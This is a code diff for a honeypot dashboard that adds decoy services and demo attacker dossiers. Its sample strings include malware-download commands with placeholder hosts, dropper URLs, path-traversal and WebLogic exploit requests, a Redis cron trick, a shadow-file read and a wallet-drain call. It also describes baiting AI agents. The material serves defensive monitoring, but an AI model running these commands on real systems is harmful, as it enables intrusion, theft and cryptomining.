@@ -1197,7 +1197,15 @@ const DECOY=[
   ['redis','Redis','6379',[' /--\\ ','|cube|',' \\--/ '],'tricks','commands'],
   ['docker','Docker API','2375',['  ## .  ',' ##### =',' \\___/  '],'hijack attempts','requests'],
   ['weblogic','WebLogic console','7001',[' .-----. ','| o   o |',' \\_____/ '],'exploit hits','requests'],
-  ['pulsar','Pulsar admin','8080',['  ))  )) ',' |( || )|',' |     | '],'uploads','requests']];
+  ['pulsar','Pulsar admin','8080',['  ))  )) ',' |( || )|',' |     | '],'uploads','requests'],
+  ['btc','Bitcoin Core','8332',[' .-----. ',' ( BTC ) ','  `---`  '],'heists','calls'],
+  ['galah','Galah LLM honeypot','8888',[' /\\_/\\ ','|* LLM|',' \\___/ '],'exploit probes','requests'],
+  ['gopot','go-pot tarpit','8089',['.=====.','|$key$|','|$key$|'],'long holds','requests'],
+  ['smtp','Postfix :25','25',['  ___  ',' |@ | ',' |__|>'],'logins & spam','connects'],
+  ['pop3','POP3 :110','110',[' .--. ',' |> | ',' `--\' '],'logins','connects'],
+  ['imap','Dovecot :143','143',[' [=]  ',' |#|=>',' [_]  '],'logins','connects'],
+  ['ftp','ProFTPD :21','21',[' _-FTP ','|_ _ >','|____|'],'files moved','connects'],
+  ['adb','Android ADB :5555','5555',[' .---. ',' |[o]| ',' |___|>'],'commands','connects']];
 const AITRAP=[
   ['ollama','Free GPU (Ollama)','11434',[' [GPU] ','|~~~~~|',' 0.5w/s'],'stolen prompts','requests'],
   ['gateway','Bait AI key','8088',[' sk-proj ','[*****]=>',' /v1/ x '],'key uses','requests'],
@@ -1372,6 +1380,7 @@ const demoDossier=ip=>{
   return {...base,speciesId:sid,traps:base.tarpitSec?3:0,timeline:tl.reverse(),commands:base.sample||[],hosts:(base.sample||[]).some(x=>/\[link\]/.test(x))?['[link]']:[],images:[],tags:[base.species],
     keys:/authorized_keys/.test(base.sample||[])?['ssh-ed25519 SHA256:Demo7FakeKeyFingerprintDoNotUse']:[],payloads:(base.sample||[]).some(x=>/wget|curl/.test(x))?['/tmp/amd64','.i1']:[],
     urls:(base.sample||[]).some(x=>/wget|curl/.test(x))?['http://185.220.101.4/b/amd64','http://45.95.147.200/static/install.sh']:[],emails:sid==='ransom'?['unlock@protonmail.example']:[],
+    galah:sid==='dropper'?['GET /cgi-bin/.%2e/.%2e/bin/sh','POST /HNAP1/']:[],gopot:sid==='dropper'?['GET /deploy.json','FTP /backups/prod-secrets.json']:[],gopotHeld:sid==='dropper'?372:0,
     banned:true,ban:{active:true,left:'22h41m',scenario:'atlas-ice/honeypot-ban',known:true},reported:'',abuseScore:0,node:'Demo',family:fm?{name:fm.name,size:fm.size,peers:fm.members.map(m=>m.ip).filter(x=>x!==ip).slice(0,12)}:null,transcript:DEMO_REPLAY,
     abuse:{enabled:true,demo:true,categories:cats,contact:'abuse@example-isp.net',net:'EXAMPLE-ISP',comment:`Honeypot (ATLAS//ICE): ${base.logins?`SSH brute force (${base.logins} login attempts); `:''}${base.cmds?`${base.cmds} commands in a honeypot; `:''}${esc(base.species).toLowerCase()} behaviour.`}};
 };
@@ -1384,6 +1393,8 @@ const reportText=d=>[`ATLAS//ICE dossier · ${d.name}`,`IP: ${d.ip} · ${d.count
   (d.payloads||[]).length?`Files dropped or run: ${d.payloads.join(', ')}`:'',
   (d.urls||[]).length?`URLs tried:\n  ${d.urls.join('\n  ')}`:'',
   (d.emails||[]).length?`Emails left: ${d.emails.join(', ')}`:'',
+  (d.galah||[]).length?`Asked the LLM honeypot:\n  ${d.galah.join('\n  ')}`:'',
+  (d.gopot||[]).length?`go-pot tarpit: ${d.gopot.join(', ')}${d.gopotHeld?` (held ${dur(d.gopotHeld)} on the longest)`:''}`:'',
   (d.abuse&&d.abuse.contact)?`Abuse contact: ${d.abuse.contact}${d.abuse.net?` (${d.abuse.net})`:''}`:'',`Timeline (newest first):\n  ${(d.timeline||[]).map(x=>x.t.replace('T',' ').slice(0,19)+'  '+x.msg).join('\n  ')}`].filter(Boolean).join('\n');
 const drawDossier=d=>{
   const r=RC[d.rarity]||'var(--cy)',sp=SPRITE[d.speciesId];
@@ -1407,6 +1418,8 @@ const drawDossier=d=>{
       ${(d.payloads||[]).length?`<h4 style="margin-top:10px">Files dropped or run</h4><div class="tchips">${d.payloads.map(f=>`<span class="tchip">${esc(f)}</span>`).join('')}</div>`:''}
       ${(d.urls||[]).length?`<h4 style="margin-top:10px">URLs it tried to download</h4><div class="tchips">${d.urls.map(u=>`<span class="tchip">${esc(u)}</span>`).join('')}</div>`:''}
       ${(d.emails||[]).length?`<h4 style="margin-top:10px">Emails it left</h4><div class="tchips">${d.emails.map(e=>`<span class="tchip">${esc(e)}</span>`).join('')}</div>`:''}
+      ${(d.galah||[]).length?`<h4 style="margin-top:10px">Asked the LLM honeypot</h4><div class="tchips">${d.galah.map(e=>`<span class="tchip">${esc(e)}</span>`).join('')}</div>`:''}
+      ${(d.gopot||[]).length?`<h4 style="margin-top:10px">go-pot tarpit${d.gopotHeld?` · held ${dur(d.gopotHeld)} on the longest`:''}</h4><div class="tchips">${d.gopot.map(e=>`<span class="tchip">${esc(e)}</span>`).join('')}</div>`:''}
       ${d.family&&d.family.peers.length?`<h4 style="margin-top:10px">Same family</h4><div class="tchips">${d.family.peers.map(p=>`<button type="button" class="tchip" data-ip="${esc(p)}">${esc(p)}</button>`).join('')}</div>`:''}</section>
     </div>
     <div class="dabuse"${d.seenOnly?' hidden':''}><h4 style="margin:0 0 4px;font-size:14px;color:var(--dim)">Report</h4>
@@ -1607,7 +1620,7 @@ const demo=()=>{
   const W=[18,10,9,6,7,6,5,4,4,5],K=Object.keys(C);
   const pick=()=>{let r=Math.random()*W.reduce((a,b)=>a+b),i=0;while((r-=W[i])>0)i++;return K[i]};
   const ip=()=>`${[45,61,80,103,118,141,185,193,212][Math.random()*9|0]}.${Math.random()*255|0}.x.x`;
-  const MSG={1:['trapped in the fake SSH banner','broke free after 42 min','back for visit 3: quicksand, a line every 60s'],2:['tries login root / 123456','$ wget http://xx.xx.xx.xx/xmrig.sh','$ cat /etc/passwd','got into the fake shell','grabbed the bait /.env from a website','left a ransom note in Elasticsearch','is 300 junk pages deep in the maze','WordPress login admin / admin123 · answered one byte a second','router# /bin/busybox ECCHI','tried the Redis cron trick: CONFIG SET dir /var/spool/cron/','AI agent called server-shell cat /etc/shadow','tried to drain the wallet to 0x8f2a…','AI agent followed the breadcrumb and checked in','AI agent is 30 steps deep in the token burner','is stealing the fake GPU (llama3.1:70b): write a convincing bank login email','used the AI key stolen from the bait .env','read /llms.txt, a file only AI agents look for'],3:['banned on every port']};
+  const MSG={1:['trapped in the fake SSH banner','broke free after 42 min','back for visit 3: quicksand, a line every 60s'],2:['tries login root / 123456','$ wget http://xx.xx.xx.xx/xmrig.sh','$ cat /etc/passwd','got into the fake shell','grabbed the bait /.env from a website','left a ransom note in Elasticsearch','is 300 junk pages deep in the maze','WordPress login admin / admin123 · answered one byte a second','router# /bin/busybox ECCHI','tried the Redis cron trick: CONFIG SET dir /var/spool/cron/','AI agent called server-shell cat /etc/shadow','tried to drain the wallet to 0x8f2a…','tried to drain the Bitcoin wallet (sendtoaddress bc1qthief9…)','tried a WebLogic exploit path (/console/css/%252e%252e%252fconsole.portal)','uploaded a Pulsar function (miner.py): code execution','AI agent followed the breadcrumb and checked in','AI agent is 30 steps deep in the token burner','is stealing the fake GPU (llama3.1:70b): write a convincing bank login email','used the AI key stolen from the bait .env','read /llms.txt, a file only AI agents look for'],3:['banned on every port']};
   const mk=(e={})=>{const st=Math.min(3,Math.max(1,+e.stage||1)),cc=C[e.country]?e.country:pick();return{stage:st,ip:e.ip||ip(),cc,country:C[cc][0],lat:C[cc][1],lon:C[cc][2],msg:e.msg||MSG[st][Math.random()*MSG[st].length|0],kind:e.kind}};
   for(let i=0;i<600;i++){const e=mk({stage:Math.random()<.62?1:Math.random()<.55?2:3});S.stages[e.stage-1]++;const c=S.countries[e.cc]||(S.countries[e.cc]={name:e.country,n:0});c.n++;if(e.stage===1)S.seconds+=900+Math.random()*4000;if(e.stage===2&&Math.random()<.4)S.ai++;if(e.stage===3)S.bans++}
   S.now=17;draw();
@@ -1661,7 +1674,7 @@ const demo=()=>{
   if(location.hash==='#public'){PUBLIC=true;for(const id of ['unlockRow','demoBox','bossBox'])$(id).hidden=true;$('credit').hidden=false;$('stat').textContent='Demo of the public page'}
   const ag=m=>new Date(now-m*60000).toISOString();
   DEC={mazePages:48210,ssh:{hits:1320,big:141,last:ag(2)},telnet:{hits:2210,big:388,last:ag(1)},mcp:{hits:9,big:9,last:ag(300)},maze:{hits:4821,big:0,last:ag(4)},
-    wp:{hits:960,big:860,last:ag(3)},ollama:{hits:410,big:37,last:ag(6)},vector:{hits:26,big:5,last:ag(200)},agentbait:{hits:61,big:23,last:ag(40)},gateway:{hits:19,big:7,last:ag(95)},canary:{hits:12,big:12,last:ag(1)},burner:{hits:388,big:388,extra:137,last:ag(1)},aiop:{hits:3,big:3,last:ag(16)},docker:{hits:1840,big:63,last:ag(3)},bait:{hits:44,big:44,last:ag(25)},es:{hits:310,big:12,last:ag(90)},eth:{hits:120,big:3,last:ag(700)},redis:{hits:540,big:61,last:ag(8)},weblogic:{hits:640,big:9,last:ag(35)},pulsar:{hits:88,big:2,last:ag(150)}};
+    wp:{hits:960,big:860,last:ag(3)},ollama:{hits:410,big:37,last:ag(6)},vector:{hits:26,big:5,last:ag(200)},agentbait:{hits:61,big:23,last:ag(40)},gateway:{hits:19,big:7,last:ag(95)},canary:{hits:12,big:12,last:ag(1)},burner:{hits:388,big:388,extra:137,last:ag(1)},aiop:{hits:3,big:3,last:ag(16)},docker:{hits:1840,big:63,last:ag(3)},bait:{hits:44,big:44,last:ag(25)},es:{hits:310,big:12,last:ag(90)},eth:{hits:120,big:3,last:ag(700)},redis:{hits:540,big:61,last:ag(8)},weblogic:{hits:640,big:9,last:ag(35)},pulsar:{hits:88,big:2,last:ag(150)},btc:{hits:1302,big:14,last:ag(11)},galah:{hits:230,big:6,last:ag(42)},gopot:{hits:57,big:9,last:ag(70)},smtp:{hits:2841,big:163,last:ag(4)},pop3:{hits:912,big:118,last:ag(9)},imap:{hits:1404,big:201,last:ag(7)},ftp:{hits:376,big:41,last:ag(23)},adb:{hits:519,big:88,last:ag(13)}};
   const M=(ip,name,species,rarity,cc,country)=>({ip,name,species,rarity,cc,country});
   FAM=[{id:'a1',name:'Rusty Hydra',size:14,countries:6,first:ag(60*24*9),last:ag(3),
       traits:[{kind:'host',label:'same dropper host',value:'[link]',n:11},{kind:'script',label:'same opening script',value:'cd /tmp ⏎ wget http://URL/xmrig.sh ⏎ chmod 0 xmrig.sh',n:9},{kind:'image',label:'same Docker image',value:'kinsing/miner:latest',n:4}],
